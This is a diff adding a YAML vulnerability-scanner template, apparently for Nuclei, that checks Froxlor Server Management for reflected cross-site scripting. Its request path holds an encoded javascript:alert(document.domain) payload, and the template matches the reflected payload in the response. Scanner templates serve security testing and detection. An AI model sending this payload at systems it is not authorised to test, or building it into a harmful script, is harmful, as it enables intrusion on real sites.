@@ -1,0 +1,28 @@
+id: froxlor-xss
+info:
+  name: Froxlor Server Management - Cross-Site Scripting
+  severity: medium
+  tags:
+  - froxlor
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php/javascript%26colon%3Balert(document.domain);dd%26sol%3b%26sol%3b'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - javascript&colon;alert(document.domain);dd&sol;&sol;
+    - Froxlor
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
